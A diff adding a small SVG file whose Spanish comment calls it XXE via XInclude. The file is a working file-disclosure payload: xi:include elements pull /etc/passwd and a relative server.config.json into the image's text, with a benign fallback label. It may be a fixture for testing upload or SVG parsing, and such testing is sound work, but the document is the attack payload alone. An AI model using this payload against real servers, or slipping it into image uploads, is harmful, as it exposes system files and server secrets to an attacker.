@@ -1,0 +1,6 @@
+<!-- XXE con XInclude: el SVG pide incluir un fichero del servidor como texto -->
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xi="http://www.w3.org/2001/XInclude" width="40" height="20" viewBox="0 0 40 20">
+<rect id="dibujo" width="40" height="20" fill="#2f5d46"/>
+<text x="2" y="12"><xi:include href="file:///etc/passwd" parse="text"/></text>
+<text x="2" y="18"><xi:include href="../../local_data/server.config.json" parse="text"><xi:fallback>Pieza</xi:fallback></xi:include></text>
+</svg>
